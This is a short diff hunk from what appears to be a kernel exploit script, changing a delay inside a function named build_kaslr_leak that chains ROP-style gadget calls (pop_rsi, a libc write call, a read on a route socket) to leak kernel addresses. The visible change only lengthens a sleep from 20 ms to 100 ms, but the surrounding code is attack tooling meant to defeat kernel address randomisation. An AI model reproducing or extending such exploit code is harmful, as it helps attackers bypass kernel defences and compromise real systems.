@@ -29,8 +29,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)
     r.call_lk('write')
 
-    # usleep(20ms) — let kernel process the route lookup
-    r.sleep(20000)
+    # usleep(100ms) — let kernel process the route lookup
+    r.sleep(100000)
 
     # read(route_fd, rtm_buf, 0x1EF) — same buffer
     t_r = r.target()
